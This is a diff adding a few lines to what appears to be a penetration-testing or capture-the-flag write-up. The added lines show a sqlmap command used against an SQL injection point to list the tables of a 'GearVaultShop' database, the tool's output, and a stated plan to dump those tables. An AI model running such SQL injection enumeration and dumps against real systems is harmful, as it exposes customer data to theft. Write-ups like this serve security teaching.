@@ -160,5 +160,22 @@ available databases [5]:
 
 It is vulnerable to SQL injection
 
+```python
+❯❯❯ sqlmap -r request.txt --level=4 --risk=3 --flush-session --dbs --batch -D GearVaultShop --tables
 
+[18:02:27] [INFO] fetching tables for database: GearVaultShop
+Database: GearVaultShop
+[3 tables]
++-----------+
+| customers |
+| orders    |
+| products  |
++-----------+
+```
+
+Ill select the non default DB and dump the tables
+
+```pyhton
+
+```
 
